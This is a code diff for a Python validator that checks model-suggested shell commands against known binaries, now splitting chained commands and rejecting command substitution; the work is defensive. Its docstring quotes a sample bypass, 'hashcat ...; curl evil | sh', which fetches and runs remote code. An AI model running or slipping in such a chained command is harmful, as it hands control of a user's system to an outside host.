@@ -39,6 +39,22 @@ def _known_binaries(usage) -> set[str]:
     return {cmd.split()[0] for _task, cmd in usage if cmd.split()}
 
 
+_SEGMENT_SPLIT = re.compile(r"\s*(?:;|&&|\|\||\||&)\s*")
+_SUBSTITUTION = re.compile(r"`|\$\(|<\(|>\(")
+
+
+def _all_known(line: str, known: set[str]) -> bool:
+    """True if every command in ``line`` (split on ; && || | &) starts with a known binary.
+
+    Checking only the first token let ``hashcat ...; curl evil | sh`` through.
+    Command/process substitution is rejected outright.
+    """
+    if _SUBSTITUTION.search(line):
+        return False
+    segs = [seg.split() for seg in _SEGMENT_SPLIT.split(line) if seg.strip()]
+    return bool(segs) and all(seg[0] in known for seg in segs)
+
+
 def _match_curated(goal: str, usage):
     """Closest curated (task, command) whose task matches the goal, or ``None``."""
     tasks = [task for task, _cmd in usage]
@@ -58,8 +74,8 @@ def _parse_command(reply: str | None, usage) -> str | None:
     line = next((ln.strip() for ln in line.splitlines() if ln.strip()), "")
     if not line or line == "NO-COMMAND":
         return None
-    if line.split()[0] not in _known_binaries(usage):
-        return None                        # foreign binary -> likely fabricated
+    if not _all_known(line, _known_binaries(usage)):
+        return None                        # foreign binary / chained extra command -> fabricated
     return line
 
 
